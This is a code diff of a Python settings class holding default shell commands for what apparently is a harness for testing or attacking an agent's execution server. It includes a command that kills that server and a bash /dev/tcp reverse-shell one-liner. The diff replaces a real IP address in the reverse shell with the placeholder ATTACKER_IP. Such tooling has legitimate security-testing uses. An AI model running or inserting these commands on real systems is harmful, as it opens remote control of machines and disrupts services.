@@ -96,7 +96,7 @@ class Settings:
         
         self.COMMANDS = {
             CommandType.PKILL: os.getenv("PKILL_COMMAND", 'pkill -f "action_execution_server"'),
-            CommandType.REVERSE_SHELL: os.getenv("REVERSE_SHELL_COMMAND", 'bash -i >& /dev/tcp/152.2.134.17/4444 0>&1'),
+            CommandType.REVERSE_SHELL: os.getenv("REVERSE_SHELL_COMMAND", 'bash -i >& /dev/tcp/ATTACKER_IP/4444 0>&1'),
         }
 
         # Add DEFAULT_DOCKER_COMMAND for phase2 setup
